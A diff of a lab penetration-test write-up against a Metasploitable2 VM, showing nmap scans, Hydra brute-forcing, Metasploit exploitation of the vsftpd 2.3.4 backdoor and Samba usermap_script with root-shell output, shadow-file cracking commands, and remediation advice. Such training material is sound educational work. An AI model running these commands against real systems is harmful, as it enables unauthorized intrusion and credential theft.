@@ -1,335 +1,391 @@
-Penetration Test Report --- Metasploitable2 (README)
-==================================================
+Detailed Command Log --- Purpose, Explanation & Analysis
+======================================================
 
-> **Important:** All testing described in this repository was carried out **only** on an intentionally vulnerable virtual machine (Metasploitable2) within an isolated lab environment owned or authorized for testing by the assessor. Do **not** run the commands in production or against systems you do not own or have explicit written permission to test.
-
-* * * * *
-
-Summary / Objective
--------------------
-
-This README documents a hands‑on penetration test performed against the Metasploitable2 vulnerable machine (IP `192.168.1.3` in this report). The goal of this assessment was to demonstrate a full vulnerability assessment and exploitation workflow: Reconnaissance → Scanning → Exploitation → Post‑exploitation → Remediation recommendations.
-
-This document contains:
-
--   Environment & prerequisites
-
--   Exact commands used (with explanations)
-
--   Expected results and how to interpret them
-
--   Post‑exploitation actions and evidence collection
-
--   Remediation & hardening guidance
-
--   Repository structure and submission checklist
+> **Scope & legal notice:** All commands and tests described below were executed against an intentionally vulnerable Metasploitable2 virtual machine in an isolated lab environment. Do **not** run these against systems you do not own or have explicit authorization to test.
 
 * * * * *
 
-Environment & Prerequisites
----------------------------
+1\. Network Reachability & Host Discovery
+-----------------------------------------
 
-**Test bed:**
+### Command
 
--   Attacker machine: Kali Linux (or another pentest distro) with Metasploit Framework, Hydra, Nmap, Telnet, Netcat, John the Ripper installed.
+`ping 192.168.1.3`
 
--   Target machine: Metasploitable2 VM (intentionally vulnerable) --- IP used in this exercise: `192.168.1.3`.
+### Purpose
 
-**Tools used:**
+Verify that the target host (Metasploitable2) is reachable on the network and measure basic latency. This is the simplest connectivity test and should be used before any further active scanning. If `ping` fails, consider network configuration issues, the host being down, or ICMP being filtered.
 
--   `nmap` --- network and service scanner
+### Expected output & interpretation
 
--   `msfconsole` --- Metasploit Framework
+-   `64 bytes from 192.168.1.3` → Host is up and reachable.
 
--   `hydra` --- password brute force tool
-
--   `telnet` / `ssh` --- remote connectivity
-
--   `netcat` (nc) --- listening & reverse shells
-
--   `john` / `unshadow` --- password cracking (if hashes extracted)
-
-**Repository items (suggested):**
-
--   `screenshots/` --- images captured during the test (evidence)
-
--   `commands.txt` --- raw command history used during the assessment
-
--   `report.pdf` --- final written report for submission
-
--   `mitigations.md` --- step‑by‑step hardening and patching guidance
+-   No reply → Host may be down or blocking ICMP; continue with TCP scans if needed.
 
 * * * * *
 
-Pre‑engagement & Legal Notice
------------------------------
+2\. Service Discovery & Version Detection
+-----------------------------------------
 
-Before any penetration test, ensure you have written authorization. The commands and techniques described here are for educational purposes and for use only in your own lab. Misuse may be illegal and unethical.
+### Command
 
-* * * * *
+`nmap -sV -p 1-1000 192.168.1.3`
 
-Reconnaissance & Scanning
--------------------------
+### Purpose
 
-### Command(s):
+Perform a TCP port scan of ports 1--1000 with service/version detection (`-sV`). This identifies open services and attempts to determine software and version numbers from banners. Version information is crucial for matching services to known vulnerabilities and selecting appropriate exploit modules.
 
-65 nmap -sV -p 1-1000 192.168.1.3
+### Breakdown of options
 
-70 nmap -sV -p 1-1000 192.168.1.3
+-   `-sV`: probe open ports to determine service/version.
 
-68 ping 192.168.1.3
+-   `-p 1-1000`: limit to the most common lower-range ports (faster than scanning all 65535 ports).
 
-### Purpose & Explanation
+### Output (selected lines) and professional interpretation
 
-1.  `ping 192.168.1.3` --- Verifies the target is reachable on the network.
+`21/tcp  open  ftp         vsftpd 2.3.4
+22/tcp  open  ssh         OpenSSH 4.7p1
+23/tcp  open  telnet      Linux telnetd
+80/tcp  open  http        Apache httpd 2.2.8
+139/445 open  netbios-ssn Samba smbd 3.X - 4.X
+512/513 open  exec/login  netkit-rsh / rlogind`
 
-2.  `nmap -sV -p 1-1000 192.168.1.3` --- Performs a TCP port scan of ports 1--1000 and attempts service/version detection (`-sV`). This identifies open ports and the services running on them and their versions (important for matching known exploits).
+-   **Port 21 --- vsftpd 2.3.4**: This exact version is historically backdoored (vsftpd 2.3.4 backdoor). A well-known Metasploit exploit targets this precise version; therefore it's a high-priority lead for exploitation.
 
-### Expected Output (example)
+-   **Port 22 --- OpenSSH 4.7p1**: Older SSH versions may contain weaknesses, but SSH usually requires valid credentials; credential attacks or private key access are common paths.
 
--   Ports commonly found on Metasploitable2: 21 (ftp vsftpd 2.3.4), 22 (ssh OpenSSH), 23 (telnet), 80 (http Apache), 139/445 (samba), 3306 (mysql), etc.
+-   **Port 23 --- Telnet (cleartext)**: Presence of telnet indicates insecure remote login; credentials, if present or weak, can be captured/used easily as text.
 
--   The `-sV` output will include service banners; note versions for exploit lookup.
+-   **Ports 139 / 445 --- Samba**: Samba often exposes file shares and, historically, RCE vulnerabilities. Enumerate shares and check for writable shares.
 
-### Notes
+-   **Ports 512/513 --- rsh / rlogin**: Deprecated remote login services that do not encrypt traffic --- indicative of intentionally vulnerable configuration.
 
-Record the open ports and service versions --- these drive the next step (exploit selection).
+### Security implication
 
-* * * * *
-
-Service Interaction & Manual Checks
------------------------------------
-
-### Command(s):
-
-66 ssh msfadmin@192.168.1.3
-
-67 telnet 192.168.1.3
-
-73 telnet 192.168.1.3
-
-### Purpose & Explanation
-
--   `ssh msfadmin@192.168.1.3` --- Attempt interactive SSH connection with known default Metasploitable account `msfadmin`. This step checks for weak/default credentials and helps verify service behavior.
-
--   `telnet 192.168.1.3` --- Connect to Telnet if open to observe banners and interactive login prompts. Telnet is insecure (clear text) and is intentionally present on Metasploitable2 to demonstrate weaknesses.
-
-### Expected Output
-
--   Telnet shows text banners and possibly a login prompt. SSH may accept a known weak/default credential in certain lab configurations.
+Record all service versions. Services with known vulnerable versions should be prioritized for controlled exploitation in a lab environment.
 
 * * * * *
 
-Automated Password Attacks (Brute Force)
-----------------------------------------
-
-### Command(s):
-
-71 hydra -L demo.txt -P demo.txt 192.168.1.3 ftp -t 4
-
-72 hydra -L demo.txt -P demo.txt 192.168.1.3 telnet -t 4
-
-### Purpose & Explanation
-
--   `hydra` is used here to attempt credential brute force against FTP and Telnet services.
-
--   `-L demo.txt` specifies the username list (one username per line).
-
--   `-P demo.txt` specifies the password list.
-
--   `-t 4` runs 4 parallel tasks to speed up the attack.
-
-### Sample Result Interpretation
-
--   If Hydra reports a valid credential pair, record it as proof of weak credentials.
-
--   Example successful result: `ftp: 192.168.1.3:21 login: msfadmin password: msfadmin`.
-
-### Mitigation Notes
-
--   Enforce strong passwords and account lockout policies; disable or firewall insecure services like Telnet; use rate limiting and multi‑factor authentication on exposed admin services.
-
-* * * * *
-
-Metasploit Exploitation Workflow
---------------------------------
-
-Below are the Metasploit console commands and the meaning behind each step. This correspond to your command history lines 1--13.
-
-### Commands & What They Do
-
-1 search vsftpd exploit
-
-2 use 0
-
-3 options
-
-4 set RHOSTS 192.168.1.3
-
-5 run
-
-6 back
-
-7 search multi samba usermap
-
-8 search multi samba user
-
-9 use 2
-
-10 options
-
-11 set RHOSTS 192.168.1.3
-
-12 run
-
-13 history
-
-### Step‑by‑step Explanation
-
-1.  `search vsftpd exploit` --- Searches Metasploit's module database for modules related to `vsftpd` (commonly `exploit/unix/ftp/vsftpd_234_backdoor`).
-
-2.  `use 0` --- Selects the first search result (index `0`). `use` loads the exploit module into the workspace.
-
-3.  `options` --- Shows required and optional configuration parameters for the loaded exploit (e.g., `RHOSTS`, `RPORT`, `LHOST`, `PAYLOAD`, etc.). Always review options before running.
-
-4.  `set RHOSTS 192.168.1.3` --- Sets the target host(s) for the exploit. `RHOSTS` accepts a single IP, range or CIDR.
-
-5.  `run` --- Launches the exploit against the configured `RHOSTS`.
-
-6.  `back` --- Returns to the Metasploit root context to perform another search or module selection.
-
-7.  `search multi samba usermap` and `8 search multi samba user` --- Additional searches looking for Samba-related modules (example: `auxiliary/scanner/smb/*` or `exploit/multi/samba/*`).
-
-8.  `use 2` --- Loads the search result at index 2 from the last search.
-
-9.  `options` --- Again inspect module options for the selected Samba module.
-
-10. `set RHOSTS 192.168.1.3` --- Configure target.
-
-11. `run` --- Execute the Samba module.
-
-12. `history` --- Lists the Metasploit CLI command history for logging and reproducibility.
-
-### Typical Outcomes
-
--   For `vsftpd_234_backdoor` exploit: a simple command shell session is usually opened because the vsftpd 2.3.4 backdoor provides an unauthenticated root shell in this intentionally vulnerable build.
-
--   For Samba modules: depending on the module, it can enumerate shares, exploit writeable shares, or leverage known Samba vulnerabilities for RCE.
-
-* * * * *
-
-Post‑Exploitation (Common Commands & Evidence Collection)
----------------------------------------------------------
-
-After obtaining a session (shell or meterpreter), follow these safe post‑exploitation steps to gather system information and evidence for the report. **Always avoid destructive commands.**
-
-### Useful Commands (Meterpreter / Shell)
-
--   `sessions` --- List active Metasploit sessions.
-
--   `sessions -i <id>` --- Interact with a session.
-
--   `background` --- Background an interactive session to return to the msfconsole prompt.
-
--   `sessions -K <id>` or `sessions -K` --- Kill a single or all sessions (used to clean up).
-
--   `sysinfo` (meterpreter) --- Get OS and architecture details.
-
--   `whoami`, `id` --- Identify the current user context.
-
--   `uname -a` --- Kernel and system information.
-
--   `pwd` / `ls -la` --- Current directory and file listing.
-
--   `hashdump` (meterpreter, requires privileges) --- Dump password hashes from `/etc/shadow`.
-
--   `ps` / `ps aux` --- List processes (for pivoting or process migration).
-
-### Evidence to Collect
-
--   Output of `sysinfo`, `whoami`, `uname -a` saved to text files in `screenshots/` or `evidence/`.
-
--   Screenshots of shells, successful Hydra output, and successful exploit console messages.
-
--   Metasploit `history` output and module options used.
-
-* * * * *
-
-Session Management (Create / Interact / Delete)
+3\. Service Interaction --- Manual Login Attempts
 -----------------------------------------------
 
-**List sessions:**
+### Commands
 
+`ssh msfadmin@192.168.1.3
+telnet 192.168.1.3`
+
+### Purpose
+
+Interact manually with services to:
+
+-   Confirm service behavior and banners.
+
+-   Test default/weak credentials (Metasploitable intentionally includes weak/loggable credentials like `msfadmin/msfadmin`).
+
+-   Capture interactive evidence (login success, last login timestamps).
+
+### Interpretation of telnet output
+
+When you connected with `telnet` you saw the Metasploitable banner:
+
+`Warning: Never expose this VM to an untrusted network!
+Login with msfadmin/msfadmin to get started`
+
+-   This confirms that the environment intentionally exposes a default account `msfadmin` that can be used to demonstrate weaknesses.
+
+-   Telnet transmits credentials in plaintext --- in real environments, this is a critical security risk.
+
+* * * * *
+
+4\. Credential Brute-Forcing (Hydra)
+------------------------------------
+
+### Commands
+
+`hydra -L demo.txt -P demo.txt 192.168.1.3 ftp -t 4
+hydra -L demo.txt -P demo.txt 192.168.1.3 telnet -t 4`
+
+### Purpose
+
+Run an automated, dictionary-based credential brute-force against FTP and Telnet services using THC-Hydra. `demo.txt` in your test likely contained a short list of common usernames and passwords for demonstration.
+
+### Hydra flags explained
+
+-   `-L demo.txt`: file containing usernames (one per line).
+
+-   `-P demo.txt`: file containing passwords (one per line).
+
+-   `-t 4`: number of parallel tasks/threads (increases attack speed).
+
+-   `ftp`, `telnet`: specify the service/protocol to target.
+
+### Results & analysis
+
+-   **FTP result**:
+
+    `login: msfadmin password: msfadmin
+    login: user password: user`
+
+    Hydra found valid credential pairs. Evidence that weak/default credentials are present and can be discovered quickly.
+
+-   **Telnet result**:
+
+    `0 valid password found`
+
+    The telnet brute force returned no valid credentials from your list (possible reasons: different credentials required, account lockout, or Hydra's telnet module being less reliable).
+
+### Security implication
+
+-   Successful credential discovery for FTP demonstrates account compromise risk. In real systems, enforce strong passwords, lockout policies, and multifactor authentication.
+
+* * * * *
+
+5\. Interactive Shell Evidence
+------------------------------
+
+### Command (Telnet result excerpt)
+
+You logged in via telnet as `msfadmin` successfully:
+
+`metasploitable login: msfadmin
+Password:
+Last login: Sun Nov 16 ...
+Linux metasploitable ...`
+
+### Purpose & significance
+
+-   Direct proof of interactive access using known credentials.
+
+-   Use this evidence in the report screenshots/evidence folder (timestamped terminal output showing successful login).
+
+* * * * *
+
+6\. Metasploit Exploitation --- vsftpd 2.3.4 Backdoor
+---------------------------------------------------
+
+### Sequence of commands
+
+`msfconsole
+search vsftpd exploit
+use 0
+options
+set RHOSTS 192.168.1.3
+run`
+
+### Step-by-step purpose & explanation
+
+-   `msfconsole`\
+    Launches Metasploit Framework console --- the primary interface to modules, payloads, and listeners.
+
+-   `search vsftpd exploit`\
+    Query Metasploit's module database for modules related to `vsftpd`. You identified `exploit/unix/ftp/vsftpd_234_backdoor` (index 0).
+
+-   `use 0`\
+    Loads the selected module into the console context. Metasploit defaults the payload to `cmd/unix/interact` if not set.
+
+-   `options`\
+    Display module-specific parameters such as `RHOSTS`, `RPORT`, and any exploit-specific settings. Always review options before execution to avoid misconfiguration.
+
+-   `set RHOSTS 192.168.1.3`\
+    Configure the module to target the Metasploitable2 host.
+
+-   `run`\
+    Execute the exploit against the configured target(s).
+
+### What happened (interpreting the output)
+
+`[*] 192.168.1.3:21 - Banner: 220 (vsFTPd 2.3.4)
+[+] 192.168.1.3:21 - Backdoor service has been spawned, handling...
+[+] 192.168.1.3:21 - UID: uid=0(root) gid=0(root)
+[*] Found shell.
+Command shell session 1 opened (192.168.1.4:33517 -> 192.168.1.3:6200)`
+
+-   The exploit triggered a backdoor implanted in vsftpd 2.3.4 which spawns a remote shell. The exploit indicates `UID: uid=0(root)` meaning the shell is running with root privileges --- this is a full compromise at the highest privilege level.
+
+-   `Command shell session 1 opened` --- Metasploit created a session object representing your remote command shell.
+
+### Security implication
+
+vsftpd 2.3.4's backdoor is a severe vulnerability: unauthenticated remote command execution leading to root shell. Production systems must be patched/updated immediately and untrusted services removed or firewalled.
+
+* * * * *
+
+7\. Post-exploit Interaction --- Evidence Collection
+--------------------------------------------------
+
+### Commands executed in the session
+
+Inside the session you ran:
+
+`whoami
+ls
+cd home
+cd msfadmin
+cat demo.txt`
+
+### Purpose & what each command shows
+
+-   `whoami` → confirms current user context (`root`) --- proves privilege level.
+
+-   `ls` → listing of root directory showing typical filesystem layout and files.
+
+-   `cd home && cd msfadmin` → demonstrates access to a user folder (msfadmin).
+
+-   `cat demo.txt` → reveals contents of a local file containing example credentials --- direct evidence of sensitive files and weak credential use.
+
+### Example of evidence you collected
+
+File `demo.txt` contained:
+
+`admin
+admin123
+meta123
+msfadmin
+loveyou123
+user
+password
+saketh
+saketh1141`
+
+-   This demonstrates existence of weak and default credentials in the target environment --- valuable proof to include in your report.
+
+* * * * *
+
+8\. Backgrounding Sessions & Session Management
+-----------------------------------------------
+
+### Commands
+
+From the console:
+
+`^Z            # Ctrl+Z pressed in msfconsole interactive session
+background    # or when prompted choose 'y' to background
 sessions
-
-**Interact with session 1:**
-
 sessions -i 1
-
-**Background current session:** inside session run:
-
-background
-
-or press `CTRL+Z`.
-
-**Kill a single session:**
-
 sessions -K 1
+sessions -K`
 
-**Kill all sessions:**
+### Purpose & explanation
 
-sessions -K
+-   **Backgrounding (`CTRL+Z` then `y`)**: Puts the interactive session into the background while keeping it alive, allowing you to return to the msfconsole prompt and run other modules or start listeners.
 
-Record session IDs and timestamps in your report for traceability.
+-   **`sessions`**: list all active sessions (shows session id, type, source/destination).
 
-* * * * *
+-   **`sessions -i <id>`**: interact with the specified session (bring it to foreground).
 
-Password Cracking (If Hashes Are Obtained)
-------------------------------------------
+-   **`sessions -K <id>`**: terminate (kill) a specific session --- useful for cleanup.
 
-**Extract hashes (example):**
+-   **`sessions -K`**: terminate all sessions.
 
--   On a compromised system, if you can access `/etc/shadow` and `/etc/passwd`, use `unshadow` to combine them:
+### Why document session management
 
-unshadow /etc/passwd /etc/shadow > crack.txt
-
--   Use John the Ripper to crack:
-
-john crack.txt
-
-john --show crack.txt # display cracked accounts
-
-**Important:** Only perform cracking on hashes from systems you are authorized to test.
+For reproducibility and audit trails, record session IDs and timestamps. Always properly close sessions to avoid leaving active shells.
 
 * * * * *
 
-Remediation & Hardening Recommendations
----------------------------------------
+9\. Additional Exploitation --- Samba usermap_script (multi/samba/usermap_script)
+-------------------------------------------------------------------------------
 
-For each finding, provide actionable remediation steps. Examples below address the commands and weaknesses discovered in this assessment.
+### Commands & purpose
 
-1.  **Disable insecure services (Telnet, FTP)**
+`search multi samba user
+use 2
+options
+set RHOSTS 192.168.1.3
+run`
 
-    -   Remove or disable Telnet and vsftpd if not required.
+-   `search multi samba user` returned `exploit/multi/samba/usermap_script`, a historical module that abuses Samba username map script configuration to execute commands.
 
-    -   Use SSH with key authentication instead of Telnet.
+-   `use 2` loads the module (Metasploit preselected a default payload `cmd/unix/reverse_netcat`).
 
-2.  **Patch and update software**
+-   `options` shows payload options; for `reverse_netcat` you must set `LHOST` and `LPORT` so the target connects back to your listener.
 
-    -   Apply vendor patches to remove known backdoors and vulnerabilities (e.g., upgrade vsftpd to non‑vulnerable versions).
+-   `set RHOSTS 192.168.1.3` configures the target.
 
-3.  **Strong authentication & account policies**
+-   `run` executes the exploit.
 
-    -   Enforce strong passwords, lockout policies, and multifactor authentication for administrative accounts.
+### What happened (interpreting the output)
 
-4.  **Network segmentation & firewalling**
+`[*] Started reverse TCP handler on 192.168.1.4:4444
+[*] Command shell session 2 opened (192.168.1.4:4444 -> 192.168.1.3:42078)
+whoami
+root`
 
-    -   Restrict access to administrative services to trusted networks only.
+-   The module started a reverse TCP handler (Metasploit listening on your Kali machine).
 
-5.  **Monitoring & intrusion detection**
+-   The target executed a payload that made a reverse connection back to your handler, creating `session 2`.
 
-    -   Deploy host and network based IDS/IPS and log forwarding to a central SIEM. Monitor for brute force attempts and unusual login patterns.
+-   `whoami` returned `root`, again demonstrating privilege escalation/full compromise via this path.
 
-6.  **Remove default credentials / insecure accounts**
+### Security implication
 
-    -   Ensure no default or well‑known demo accounts are present on production systems.
+Samba misconfigurations or older vulnerable versions can allow remote code execution. This emphasizes the need to update Samba, enforce least privilege configuration, and restrict SMB access via network segmentation.
+
+* * * * *
+
+10\. Reverse Shell vs Bind Shell --- Clarification
+------------------------------------------------
+
+-   **Reverse shell (reverse TCP)**: The target connects back to the attacker's listening port. Advantages: bypasses firewalls that block incoming connections to the target, commonly used by Metasploit payloads (you configured an LHOST on your Kali VM and the target connected back).
+
+-   **Bind shell**: The target listens on a port and the attacker connects to it. Easier to detect and block with firewalls when inbound traffic to the target is restricted.
+
+You used both patterns: vsftpd spawned a backdoor/bind-like connection (module handled it) and the Samba module used a reverse handler (Metasploit listener).
+
+* * * * *
+
+11\. Evidence & Logging --- What to save for your report
+------------------------------------------------------
+
+For academic submission, include the following artifacts:
+
+1.  **Nmap output** (timestamped) --- raw and annotated with interpretation.
+
+2.  **Hydra output** --- show successful credentials discovered (screenshot + raw output).
+
+3.  **Telnet/SSH login screenshot** --- show interactive banner and login success.
+
+4.  **Metasploit console logs** --- search, module options, exploit run and `Command shell session X opened` messages.
+
+5.  **Session output** --- `whoami`, `uname -a`, `cat demo.txt` etc. saved to files in `/evidence` folder.
+
+6.  **Command history** (`history` output or `commands.txt`) --- for reproducibility.
+
+7.  **Screenshots** of important steps (nmap, hydra, msfconsole, interactive shell, file contents).
+
+8.  **A short video clip or GIF** of exploit success (optional but useful for demonstrations).
+
+* * * * *
+
+12\. Cleanup & Responsible Testing
+----------------------------------
+
+### Commands (examples)
+
+`sessions -K        # kill all sessions
+# If you created any files on the target as part of testing, remove them (with caution)
+rm /tmp/yourfile
+# On the attacker VM, remove sensitive logs if necessary and revert VM snapshot`
+
+### Purpose
+
+Always clean up after tests and revert the target VM to a clean snapshot. This prevents unintended persistence of shells, avoids accidental lateral movement in shared lab networks, and ensures the VM remains in its baseline state for future tests.
+
+* * * * *
+
+13\. Remediation Recommendations (Actionable & Prioritized)
+-----------------------------------------------------------
+
+1.  **Patch**: Upgrade vsftpd, Samba, OpenSSH, Apache, BIND, and other services to supported, patched versions.
+
+2.  **Remove/Disable insecure services**: Disable Telnet, rsh, rlogin, and other legacy services; use SSH with strict key-based authentication.
+
+3.  **Network segmentation & firewall rules**: Restrict access to management services to trusted subnets; block unnecessary ports at perimeter/firewalls.
+
+4.  **Account hygiene**: Remove default/demo accounts; enforce strong password policies and MFA for privileged accounts.
+
+5.  **Monitoring & detection**: Deploy host/network IDS rules to detect known exploit signatures, brute-force attempts, and unusual reverse connections. Log forwarding to SIEM for alerting.
+
+6.  **Configuration hardening**: Apply CIS/OS hardening recommendations for Linux and network services; disable unnecessary modules; use least privilege for Samba shares.
+
+7.  **Regular vulnerability scans**: Incorporate scheduled scanning and patch cycles; verify fixes with follow-up tests.
